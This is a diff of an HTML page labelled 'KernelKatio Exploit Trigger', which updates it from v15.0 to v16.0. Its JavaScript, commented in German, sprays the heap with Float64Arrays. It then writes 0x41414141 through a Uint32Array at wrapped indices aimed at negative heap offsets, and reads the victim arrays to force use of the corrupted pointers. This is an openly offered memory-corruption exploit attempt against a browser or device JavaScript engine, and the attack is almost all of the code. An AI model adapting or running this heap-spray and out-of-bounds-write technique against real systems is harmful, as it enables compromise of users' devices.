@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio Exploit Trigger v15.0 (Metadata Strike)</title>
+    <title>KernelKatio Exploit Trigger v16.0 (Pointer Hijack)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; margin: 0; display: flex; flex-direction: column; min-height: 100vh; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -14,7 +14,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v15.0</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v16.0</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
     <div id="credits">❤️ Built by <span>KernelKatio</span> | Special thanks to <span>Dr. Senior</span> & <span>BreadJS</span> ❤️</div>
@@ -35,48 +35,66 @@
         }
 
         function init() {
-            statusEl.textContent = `Status: Jemalloc Metadata Strike v15.0`;
-            uiLog(`--- JEMALLOC METADATA STRIKE v15.0 ---`);
+            statusEl.textContent = `Status: Pointer Hijack v16.0`;
+            uiLog(`--- TARGETED POINTER HIJACK v16.0 ---`);
 
             try {
-                // 1. Wir allokieren ein paar Buffer, um den Heap zu stabilisieren
-                let spray = [];
-                for (let i = 0; i < 100; i++) {
-                    spray.push(new ArrayBuffer(256));
+                // 1. Wir erstellen Opfer-Arrays (Float64Array) und einen Spray
+                let victims = [];
+                for (let i = 0; i < 1000; i++) {
+                    victims.push(new Float64Array(16)); 
                 }
+                uiLog(`Phase 1: Sprayed 1000 Float64Arrays.`);
 
-                // 2. Unser verwundbarer Buffer
+                // 2. Der verwundbare Buffer
                 let vulnBuffer = new ArrayBuffer(256);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Phase 1: Targeting jemalloc chunk headers (-8 and -16 bytes)...");
+                uiLog("Phase 2: Overwriting pointers at specific offsets (-4, -20, -32, -72)...");
 
-                // 3. Die gezielten Schläge auf die Metadaten
-                // Index 0xFFFFFFFF = -4 Bytes (Daten-Ende des Vorgängers)
-                // Index 0xFFFFFFFE = -8 Bytes (Jemalloc Size/Flags)
-                // Index 0xFFFFFFFC = -16 Bytes (Jemalloc Arena/Pointer)
-                
-                let targets = [0xFFFFFFFF, 0xFFFFFFFE, 0xFFFFFFFC];
-                
+                // Diese Offsets kommen direkt aus BreadJS' Heap Dump
+                // Umgerechnet in Uint32Array-Elemente (Offset / 4)
+                let targets = [
+                    { bytes: -4, elem: 1 },
+                    { bytes: -20, elem: 5 },
+                    { bytes: -32, elem: 8 },
+                    { bytes: -72, elem: 18 }
+                ];
+
                 for (let i = 0; i < targets.length; i++) {
-                    let idx = targets[i];
+                    let hugeIndex = 0xFFFFFFFF - (targets[i].elem - 1);
                     try {
-                        uiLog(`Writing 0xFFFFFFFF at index 0x${(idx>>>0).toString(16)}...`);
-                        vulnView32[idx] = 0xFFFFFFFF;
+                        // Wir überschreiben mit einem ungültigen Pointer
+                        vulnView32[hugeIndex] = 0x41414141; 
+                        uiLog(`Wrote 0x41414141 at offset ${targets[i].bytes} bytes.`);
                     } catch (e) {
-                        uiLog(`Write failed: ${e.message}`, true);
+                        uiLog(`Write failed at ${targets[i].bytes}: ${e.message}`, true);
                     }
                 }
 
-                uiLog("Phase 2: Forcing Garbage Collection to trigger allocator panic...", true);
+                uiLog("Phase 3: Forcing usage of corrupted pointers...", true);
                 
-                // Erzwinge eine GC, damit jemalloc die korrupten Header parst
-                for (let i = 0; i < 10; i++) {
-                    let temp = new ArrayBuffer(1024 * 1024);
+                // 3. Wir zwingen die Engine, auf die Opfer-Arrays zuzugreifen
+                let crashTriggered = false;
+                for (let i = 0; i < victims.length; i++) {
+                    try {
+                        // Zugriff auf das Array. Wenn der Header korrupt ist, crasht es hier.
+                        let val = victims[i][0]; 
+                    } catch (e) {
+                        uiLog(`Crash/Error triggered at array ${i}: ${e.message}`, true);
+                        crashTriggered = true;
+                        break;
+                    }
                 }
 
-                uiLog(`No crash. The chunk headers survived.`, true);
-                statusEl.textContent = `Status: Failed to crash jemalloc.`;
+                if (!crashTriggered) {
+                    // Erzwinge GC für die Pointer
+                    for (let i = 0; i < 5; i++) {
+                        let temp = new ArrayBuffer(1024 * 1024);
+                    }
+                    uiLog(`No immediate crash. Pointers might not be in the execution path.`, true);
+                    statusEl.textContent = `Status: Failed to trigger crash.`;
+                }
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
